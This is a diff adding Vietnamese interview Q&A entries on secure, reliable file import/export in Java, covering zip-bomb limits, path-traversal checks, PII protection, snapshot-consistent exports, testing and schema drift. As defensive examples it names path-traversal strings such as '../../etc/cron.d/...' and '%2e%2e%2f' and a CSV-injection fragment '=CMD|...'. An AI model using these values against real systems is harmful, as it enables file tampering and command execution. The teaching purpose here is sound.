+          - **Dung lượng nén & Tỷ lệ giải nén (`.xlsx` / `.zip`):** Bật `ZipSecureFile.setMinInflateRatio(0.01d)` và `setMaxEntrySize(...)` trong Apache POI để ngắt ngay nếu một entry XML bên trong giải nén phình bất thường gấp > 100 lần kích thước nén.
+          - **Độ sâu lồng nhau & Độ dài token (JSON/XML):** Trên Jackson 2.15+, dùng `StreamReadConstraints.builder().maxNestingDepth(100).maxStringLength(1_000_000)` để tránh `StackOverflowError` hoặc OOM khi gặp chuỗi JSON khổng lồ.
+          - **Số cột, độ dài ô & số dòng (CSV):** Giới hạn tối đa số cột/dòng (VD `maxColumns = 200`, `maxCharsPerColumn = 64KB`, `maxRows = 1_000_000`) và đặt timeout cho cả pha parse lẫn pha ghi DB.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          // Chặn Zip Bomb Excel + giới hạn độ sâu JSON bằng cấu hình tường minh
+          ZipSecureFile.setMinInflateRatio(0.01); // Ngắt nếu tỷ lệ nén > 100:1
+          StreamReadConstraints constraints = StreamReadConstraints.builder()
+              .maxNestingDepth(64).maxStringLength(512_000).build();
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy kiểm tra kích thước chỉ ở `Content-Length` HTTP hoặc sau khi đọc hết:** Nếu tải qua stream chunked transfer hoặc giải nén `.gz`/`.xlsx`, kẻ tấn công có thể gửi tệp nén nhỏ nhưng bung cực lớn — phải bọc `InputStream` bằng `BoundedInputStream` đếm byte **trong lúc đang giải nén**, không chờ tải xong mới đếm!
+          - Ngoài `maxFileSize`, đừng quên giới hạn tổng thời gian chạy tối đa của một job (wall-clock deadline) để tránh tệp gửi chậm (Slowloris) giữ worker mãi.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ kiểm tra đường dẫn, tên tệp và quyền truy cập khi người dùng cung cấp tệp nhập hoặc đích xuất như thế nào?"
+        knowledge: "Bảo mật thao tác tệp (CWE-22 Path Traversal): không ghép trực tiếp tên tệp người dùng vào đường dẫn hệ thống, chuẩn hóa đường dẫn (`Path.normalize()`) và kiểm tra nằm trong thư mục gốc cho phép, xác thực MIME/magic bytes và kiểm tra quyền truy cập của người dùng."
+        answer: |
+          **Trả lời trực diện:**
+          Không bao giờ ghép trực tiếp tên tệp hay đường dẫn do người dùng gửi vào `Path` hệ thống vì dễ dính lỗ hổng **Path Traversal (`../../etc/cron.d/...`, CWE-22)**; mình luôn tự sinh **tên tệp nội bộ bằng UUID**, hoặc chuẩn hóa `resolve().normalize().startsWith(baseDir)` kết hợp kiểm tra **magic bytes** và phân quyền sở hữu theo `tenantId`/`userId`.
+
+          **Các chốt chặn bảo mật thao tác tệp:**
+          - **Chống Path Traversal & Symlink:** Khi buộc phải dùng tên tệp/thư mục con từ đầu vào, tách riêng `Path.of(userFilename).getFileName()` hoặc kiểm tra `resolved.toRealPath().startsWith(baseDir.toRealPath())`; tốt nhất là lưu file upload dưới `UUID` làm key vật lý và chỉ giữ tên file gốc của người dùng làm metadata đã sanitize.
+          - **Xác thực định dạng thật (Magic Bytes):** Không tin đuôi mở rộng `.xlsx`/`.csv` hay header `Content-Type` từ client; kiểm tra chữ ký byte đầu tệp (`50 4B 03 04` cho `.xlsx`/`.zip`) hoặc parser cấu trúc trước khi xử lý.
+          - **Kiểm soát quyền truy cập (BOLA/IDOR):** Khi người dùng tải file xuất hoặc báo cáo lỗi qua `/exports/{id}/download`, luôn xác minh `exportJob.tenantId().equals(callerTenantId)` và tạo URL tải có thời hạn ngắn nếu dùng S3.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          Path baseDir = Path.of("/var/app/imports").toRealPath();
+          Path target = baseDir.resolve(safeUuid + ".csv").normalize();
+          if (!target.startsWith(baseDir)) {
+              throw new SecurityException("Path traversal bị chặn: " + target);
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy kiểm tra bằng `String.contains("..")`:** Kẻ tấn công có thể vượt qua bằng URL encoding (`%2e%2e%2f`), backslash `..\` trên Windows, hoặc ký tự null byte; cách an toàn chuẩn xác duy nhất là **`Path.normalize().startsWith(baseDir)`** kết hợp đặt tên file lưu trữ bằng `UUID`.
+          - Không dùng đường dẫn thư mục chứa tệp người dùng cung cấp làm nơi phục vụ web tĩnh trực tiếp (tránh nguy cơ thực thi script hoặc Stored XSS khi tải file HTML/SVG giả dạng CSV).
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ bảo vệ dữ liệu cá nhân và bí mật nghiệp vụ trong tệp tạm, log, báo cáo lỗi và tệp xuất ra sao?"
+        knowledge: "Bảo vệ dữ liệu nhạy cảm xuyên suốt vòng đời tệp: mã hóa hoặc phân quyền chặt thư mục tạm và dọn dẹp ngay trong `finally`, che thông tin mật (PII/card/secret) trước khi ghi log hoặc báo cáo lỗi, và kiểm soát quyền tải xuống tệp xuất có thời hạn."
+        answer: |
+          **Trả lời trực diện:**
+          Dữ liệu nhạy cảm (PII, thông tin thẻ, lương, bí mật kinh doanh) phải được bảo vệ ở **mọi điểm dừng của tệp** — từ lúc nằm ở file tạm, trong log ứng dụng, trong báo cáo lỗi trả về cho tới file xuất cuối cùng — bằng mã hóa/phân quyền chặt, xóa tệp tạm ngay trong `finally`, masking log và giới hạn quyền tải xuống.
+
+          **Các lớp bảo vệ theo vòng đời tệp:**
+          - **Tệp tạm (Temp Files / `SXSSFWorkbook` XML):** Tạo tệp tạm trong thư mục riêng của ứng dụng với quyền POSIX `0600` (`rw-------`, không cho user khác trên cùng OS đọc `/tmp`), mã hóa ổ đĩa (hoặc S3 SSE-KMS), và **bắt buộc xóa trong khối `finally`** (`Files.deleteIfExists` / `wb.dispose()`).
+          - **Log & Báo cáo lỗi:** Tuyệt đối không log nguyên dòng CSV/JSON thô khi có lỗi parse nếu bảng có cột nhạy cảm; chỉ log `jobId`, `rowNumber`, `fieldName`, `errorCode`, và che (mask) `rejectedValue` với các trường đánh dấu nhạy cảm.
+          - **Tệp xuất (Export Files):** Kiểm tra quyền export theo cột (field-level authorization — nhân viên thường không xuất được cột lương/CCCD), đặt thời hạn tự hủy (TTL retention, VD tự xóa sau 24h–7 ngày) và kiểm soát truy cập khi tải.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          Path tempFile = Files.createTempFile(secureAppTempDir, "import-", ".tmp");
+          try {
+              processFile(tempFile);
+          } finally {
+              Files.deleteIfExists(tempFile); // Luôn dọn file tạm kể cả khi job crash giữa chừng
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy bảo mật với file xuất CSV:** Khi người dùng xuất dữ liệu nhạy cảm ra CSV rồi mở trên máy cá nhân, tệp nằm ngoài tầm kiểm soát của ứng dụng -> với dữ liệu cực nhạy cảm cần ghi watermark/audit log (`ai đã xuất`, `lúc nào`, `bao nhiêu dòng`, `bộ lọc gì`), giới hạn dung lượng xuất theo quyền, và có thể hỗ trợ mã hóa ZIP/PGP theo yêu cầu tuân thủ.
+          - Nhớ đặt job dọn dẹp định kỳ cho các file mồ côi nếu JVM bị `kill -9` trước khi kịp chạy khối `finally`.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ bảo đảm dữ liệu xuất từ nhiều bảng nhất quán tại cùng một thời điểm khi hệ thống vẫn có giao dịch cập nhật như thế nào?"
+        knowledge: "Bảo đảm tính nhất quán thời điểm (point-in-time snapshot consistency) khi xuất dữ liệu lớn đa bảng: sử dụng mức cô lập `REPEATABLE READ` / `SNAPSHOT` của cơ sở dữ liệu (hoặc đọc từ read-replica tại một mốc LSN/SCN cố định) thay vì nhiều câu SELECT tách rời thời điểm."
+        answer: |
+          **Trả lời trực diện:**
+          Nếu chạy nhiều câu `SELECT` hoặc phân trang nhiều lần ở mức `READ_COMMITTED` mặc định trong lúc hệ thống vẫn có giao dịch ghi, tệp xuất ra sẽ bị **lệch thời điểm** (bảng tổng hợp ở giây `t0`, bảng chi tiết ở giây `t5`, hoặc bị lặp/sót dòng khi dữ liệu thay đổi); để đảm bảo nhất quán tại cùng một thời điểm (**point-in-time snapshot**), mình bọc toàn bộ quá trình đọc xuất trong **một transaction `REPEATABLE READ` (Snapshot Isolation) `readOnly = true`** (ưu tiên chạy trên Read Replica).
+
+          **Cơ chế & lưu ý theo từng loại DBMS:**
+          - **PostgreSQL / MySQL InnoDB (`REPEATABLE READ`):** Nhờ MVCC, mọi câu `SELECT` bên trong cùng một transaction `REPEATABLE READ` đều nhìn thấy đúng **một ảnh chụp nhất quán tại thời điểm câu truy vấn đầu tiên bắt đầu**, hoàn toàn miễn nhiễm với các `INSERT/UPDATE/DELETE` commit sau đó từ luồng khác!
+          - **Tách tải khỏi Primary DB:** Nếu tệp xuất mất 10 phút đọc hàng triệu dòng, không nên giữ transaction `REPEATABLE READ` lâu trên Primary (làm cản trở `VACUUM`/tăng undo log trên DB chính) — hãy chạy trên **Read Replica** (hoặc tạm dừng replication trên replica chuyên dụng cho export lớn nếu cần).
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          try (Connection conn = replicaDataSource.getConnection()) {
+              conn.setReadOnly(true);
+              conn.setTransactionIsolation(Connection.TRANSACTION_REPEATABLE_READ);
+              conn.setAutoCommit(false);
+              // Toàn bộ header + nhiều bảng chi tiết dưới đây đọc từ CÙNG một snapshot thời điểm:
+              exportOrdersAndLineItemsStreaming(conn, outputStream);
+              conn.commit();
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy với Keyset Pagination chạy qua nhiều request HTTP/transaction tách rời:** Nếu bạn đọc trang 1 ở `tx1` lúc `10:00:00`, rồi mở `tx2` đọc trang 2 lúc `10:00:05`, thì `tx2` **không nằm trong cùng snapshot** với `tx1` -> các bản ghi sửa đổi giữa chừng vẫn gây lệch nhất quán! Phải giữ **1 connection + 1 transaction `REPEATABLE READ`** dùng streaming cursor (`setFetchSize`) suốt phiên xuất.
+          - Nếu xuất ở PostgreSQL Read Replica mà replica đang nhận replication stream xung đột với snapshot quá lâu (> `max_standby_streaming_delay`), truy vấn export có thể bị hủy (`canceling statement due to conflict with recovery`) -> cần theo dõi cấu hình replica và tối ưu tốc độ streaming xuất.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Bạn sẽ lựa chọn xuất toàn bộ dữ liệu hay chỉ phần thay đổi và quản lý mốc đồng bộ giữa hai hệ thống ra sao?"
+        knowledge: "So sánh full export (đơn giản, tự đồng bộ lại toàn trạng thái nhưng tốn băng thông và tải DB) với incremental/delta export (dựa trên cột `updated_at` kèm ID phá vỡ hòa, chuỗi tăng đơn điệu hoặc CDC log) và cách quản lý watermark an toàn không bỏ sót giao dịch đang mở."
+        answer: |
+          **Trả lời trực diện:**
+          Với bảng nhỏ hoặc định kỳ đối soát sửa sai toàn phần, mình dùng **Full Export**; với hệ thống đồng bộ thường xuyên quy mô lớn, mình dùng **Incremental (Delta) Export** dựa trên **high-watermark (`updated_at` + `id` tie-breaker hoặc sequence/CDC log)** kèm vùng đệm an toàn (safety overlap) để không bỏ sót giao dịch commit muộn.
+
+          **Bảng so sánh Full vs Incremental Export:**
+
+          | Tiêu chí | Full Export | Incremental / Delta Export |
+          |---|---|---|
+          | **Độ đơn giản & Độ tin cậy** | Cao: tự chữa lành nếu mất bản ghi trước đó, bắt được cả `DELETE`. | Phức tạp hơn: cần xử lý `DELETE` (bằng soft-delete/tombstone) và quản lý watermark. |
+          | **Tải DB & Băng thông** | Rất nặng khi bảng hàng triệu dòng. | Rất nhẹ: chỉ xuất phần thay đổi từ lần chạy trước. |
+
+          **Quản lý Watermark an toàn tránh mất dữ liệu:**
+          - **Bẫy bỏ sót giao dịch đang mở (In-flight Transaction Gap):** Transaction A gán `updated_at = 10:00:00.100` nhưng mất `500ms` mới `COMMIT` lúc `10:00:00.600`. Nếu job export chạy lúc `10:00:00.300` lấy mốc `NOW()` làm watermark mới, lần chạy sau lọc `> 10:00:00.300` sẽ **mất vĩnh viễn** bản ghi của Transaction A!
+          - **Giải pháp chuẩn:** (1) Đặt cận trên watermark lùi lại một khoảng an toàn (`upperBound = NOW() - 5 seconds`, hoặc dùng `pg_snapshot_xmin` trên PostgreSQL), hoặc (2) đọc từ **CDC / Transactional Outbox** (Debezium / WAL) với thứ tự commit tuyệt đối, kèm cơ chế `UPSERT` idempotent ở bên nhận nếu dùng overlap window.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```sql
+          -- Xuất tăng dần an toàn: lùi cận trên 5s tránh bỏ sót tx chưa commit + dùng (updated_at, id) làm tie-breaker
+          SELECT id, sku, updated_at, is_deleted
+          FROM products
+          WHERE (updated_at, id) > (?, ?)
+            AND updated_at <= (NOW() - INTERVAL '5 seconds')
+          ORDER BY updated_at ASC, id ASC;
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy cứng `DELETE`:** Nếu bảng nguồn cho phép `DELETE FROM products` vật lý, incremental query theo `updated_at` **không thể phát hiện bản ghi đã bị xóa** -> bắt buộc dùng soft-delete (`deleted_at`), bảng audit tombstone hoặc CDC!
+          - Kết hợp **Incremental hằng giờ/ngày + Full Export/Reconciliation cuối tuần** để vừa nhanh vừa tự đối soát sửa lệch.
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        question: "Bạn sẽ tổ chức kiểm thử với tệp hợp lệ, tệp lỗi, dữ liệu biên và dữ liệu rất lớn để đánh giá độ tin cậy ra sao?"
+        knowledge: "Chiến lược kiểm thử đa chiều cho import/export: bộ fixture tệp chuẩn, tệp lỗi cú pháp/BOM/encoding, trường hợp biên (tệp rỗng, chỉ có header, ô chứa xuống dòng/công thức), kiểm thử tải với tệp kích thước lớn giới hạn heap (`-Xmx`) để xác minh streaming thực sự."
+        answer: |
+          **Trả lời trực diện:**
+          Kiểm thử luồng import/export không thể chỉ test một tệp CSV 5 dòng đẹp mắt; mình xây dựng **bộ fixture 4 nhóm** (hợp lệ, lỗi cú pháp/encoding, trường hợp biên dị biệt, và tệp rất lớn chạy dưới giới hạn heap `-Xmx` nhỏ) kết hợp kiểm thử **Round-Trip (`Export -> Re-import`)** trên DB thật bằng Testcontainers.
+
+          **4 nhóm ca kiểm thử bắt buộc cho mọi tính năng Import/Export:**
+          1. **Tệp hợp lệ & Round-Trip:** Xuất dữ liệu ra tệp rồi nhập ngược lại vào hệ thống sạch, đối chiếu số tiền `BigDecimal`, ngày múi giờ, Unicode tiếng Việt/emoji và số `0` đầu mã giữ nguyên 100%.
+          2. **Tệp lỗi cú pháp & bảo mật:** Sai encoding (Windows-1252 giả UTF-8), có UTF-8 BOM `\uFEFF`, dấu nháy CSV chưa đóng, XML chứa payload XXE, Excel Zip Bomb, chuỗi `=CMD|...` (CSV injection).
+          3. **Dữ liệu biên:** Tệp `0 byte`, tệp chỉ có dòng header không có dữ liệu, file có `CRLF`/`LF` trộn lẫn, ô chứa dấu `,` và `\n` bên trong dấu nháy, trùng khóa trong cùng tệp.
+          4. **Tệp cực lớn với giới hạn RAM (`-Xmx256m`):** Sinh tệp 500,000 dòng chạy dưới heap nhỏ `-Xmx256m` để **chứng minh cơ chế streaming hoạt động thật** (không bị OOM và không giữ kết nối quá lâu).
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          @Test
+          void shouldImport500kRowsUnder256MbHeapLimit() {
+              // Chạy với JVM arg -Xmx256m để xác minh parser & writer streaming O(1) memory thật sự
+              ImportSummary summary = importService.importCsv(generateLargeCsvStream(500_000));
+              assertEquals(500_000, summary.insertedCount());
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy test hiệu năng bằng mock DB:** Nếu test tệp 500k dòng mà mock `repository.saveAll()` bằng `no-op`, bạn không kiểm chứng được lỗi vượt giới hạn tham số SQL, lỗi transaction timeout hay lỗi deadlock batch! Luôn chạy ít nhất 1 test lô lớn với Testcontainers DB thật.
+          - Lưu các tệp fixture hỏng (BOM, CRLF, Windows-1252) dưới dạng byte thô trong `src/test/resources/fixtures/` và đừng để IDE tự format lại encoding hay line-ending của chúng (khóa bằng `.gitattributes binary`).
+        readmeRelated:
+          anchorList: []
+      - index: 6
+        question: "Bạn sẽ đo thời gian, bộ nhớ và tỉ lệ bản ghi lỗi của luồng import/export để xác định điểm nghẽn như thế nào?"
+        knowledge: "Quan sát hiệu năng và đo lường điểm nghẽn: tách riêng thời gian từng pha (I/O đọc tệp, parse, validate/tra cứu DB, ghi batch), theo dõi lượng cấp phát bộ nhớ/GC, thông lượng bản ghi/giây và tỷ lệ lỗi theo nguồn đối tác."
+        answer: |
+          **Trả lời trực diện:**
+          Để tối ưu đúng chỗ thay vì đoán mò, mình gắn **đo lường (instrumentation) tách riêng từng pha** trong pipeline (`io_read_ms`, `parse_ms`, `db_lookup_validate_ms`, `db_write_batch_ms`), kết hợp theo dõi **heap/GC allocation** và **tỷ lệ lỗi theo từng đối tác/mã lỗi** trên dashboard Prometheus/Grafana.
+
+          **Phương pháp xác định đúng điểm nghẽn:**
+          - **Phân rã thời gian theo từng pha (Phase Timing):**
+            - Nếu `db_lookup_validate_ms` chiếm 80% tổng thời gian -> dấu hiệu `N+1` query khi kiểm tra khóa ngoại, cần gom truy vấn theo lô hoặc cache bảng danh mục.
+            - Nếu `db_write_batch_ms` chậm -> kiểm tra bật `reWriteBatchedInserts`, tối ưu `chunkSize`, hoặc quá nhiều index trên bảng đích.
+            - Nếu `parse_ms` / GC pause cao -> kiểm tra dùng nhầm DOM/tree thay vì streaming, hoặc cấp phát quá nhiều `SimpleDateFormat` / `ObjectMapper` trong vòng lặp.
+          - **Chỉ số nghiệp vụ & chất lượng nguồn (Data Quality Metrics):** Theo dõi `rows_per_second`, `job_error_rate` gắn tag `partnerId` và `errorStage` (`SYNTAX` vs `SCHEMA` vs `BUSINESS`). Tỷ lệ lỗi tăng đột biến ở một đối tác cảnh báo sự cố dữ liệu trước khi khách hàng phàn nàn.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          // Ghi nhận Micrometer Timer riêng cho từng pha của một lô 500 dòng
+          parseTimer.record(() -> parseChunk(rawRows));
+          validateTimer.record(() -> batchValidateWithDb(dtos));
+          writeTimer.record(() -> batchUpsert(validDtos));
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Cardinality Explosion trên Prometheus Metrics:** Tuyệt đối không gắn `jobId`, `filename` hay `rowNumber` làm label/tag của Prometheus metric (sẽ làm nổ hàng triệu time-series chết Prometheus!); các thông tin chi tiết theo từng job chỉ ghi vào **structured log / database** hoặc **OpenTelemetry trace span**, còn metric chỉ gắn tag có tập giá trị nhỏ như `partner`, `format`, `stage`.
+          - Ngoài `records/sec`, hãy theo dõi cả `heap used after GC` xuyên suốt file lớn để phát hiện rò rỉ bộ nhớ chậm (như quên `EntityManager.clear()` hoặc giữ hết danh sách kết quả trong RAM).
+        readmeRelated:
+          anchorList: []
+      - index: 7
+        question: "Bạn sẽ xử lý tình huống một đối tác đổi cấu trúc tệp mà không báo trước, trong khi các tác vụ nhập đang chạy hằng ngày như thế nào?"
+        knowledge: "Ứng phó khi đối tác thay đổi cấu trúc đột ngột: kiểm chứng schema sớm ở đầu pipeline để chặn dữ liệu sai trước khi ghi vào hệ thống, phân lập tệp lỗi vào vùng cách ly (quarantine) kèm cảnh báo ngay cho đội vận hành và giữ pipeline linh hoạt chuyển về adapter tương thích."
+        answer: |
+          **Trả lời trực diện:**
+          Khi đối tác âm thầm đổi tên cột, đổi thứ tự hoặc thay đổi định dạng mà không báo trước, nguyên tắc sống còn là **Schema Gate Fail-Fast ở ngay đầu pipeline** để chặn tuyệt đối việc nạp dữ liệu méo mó vào bảng chính, **đưa tệp vào vùng cách ly (Quarantine)**, bắn cảnh báo ngay cho đội vận hành/đối tác và triển khai **Adapter tương thích** để chạy lại tệp đã giữ nguyên bản.
+
+          **Quy trình ứng phó kỹ thuật 4 bước:**
+          1. **Chặn sớm bằng Preflight Schema Gate:** Ngay bước đầu đọc header/schema (hoặc thử parse `100` dòng đầu trong dry-run), nếu thiếu cột bắt buộc, xuất hiện cột lạ (khi strict), hoặc tỷ lệ lỗi vượt ngưỡng (VD `> 20%`), **dừng job trước khi chạm vào bảng chính** -> bảo vệ toàn vẹn dữ liệu production.
+          2. **Cách ly nguyên trạng (Quarantine Raw File):** Lưu giữ nguyên vẹn tệp gốc đối tác gửi vào bucket/thư mục `quarantine/{partner}/{date}/` kèm metadata chẩn đoán (diff cột cũ vs mới) và gửi alert Slack/PagerDuty ngay.
+          3. **Khắc phục linh hoạt không sửa lõi:** Nhờ kiến trúc Ports & Adapters (hoặc bảng cấu hình mapping động theo đối tác), bổ sung `PartnerV2MappingAdapter` ánh xạ cấu trúc mới về Canonical DTO trong vài phút mà không động vào logic validate/DB.
+          4. **Replay an toàn:** Sau khi triển khai adapter mới (hoặc đối tác gửi lại file đúng), chạy lại chính tệp trong vùng quarantine một cách lũy đẳng (idempotent).
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          HeaderDiff diff = schemaValidator.diffHeaders(expectedColumns, actualHeaders);
+          if (!diff.missingRequired().isEmpty()) {
+              quarantineService.moveRawFile(jobId, rawFile, diff);
+              alertService.notifyPartnerSchemaBreak(partnerId, diff);
+              throw new SchemaDriftException("Đối tác đổi cấu trúc header: thiếu " + diff.missingRequired());
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy nguy hiểm nhất:** Đối tác **đổi vị trí cột hoặc đổi ngữ nghĩa/đơn vị** nhưng giữ nguyên tên cột cũ (VD đổi cột `amount` từ `VND` sang `USD` hoặc đổi `MM/dd/yyyy` sang `dd/MM/yyyy`) -> ngoài kiểm tra tên header, nên bổ sung **kiểm tra phân bố thống kê / sanity check** (VD trung bình giá trị đơn đột ngột giảm 20,000 lần hoặc ngày tháng nhiều dòng > 12 bị lỗi parse) để chặn sớm trước khi promote từ Staging!
+          - Không bao giờ xóa tệp gốc của đối tác khi job lỗi; luôn lưu nguyên bản ít nhất theo chính sách retention để replay sau khi vá adapter.
+        readmeRelated:
+          anchorList: []
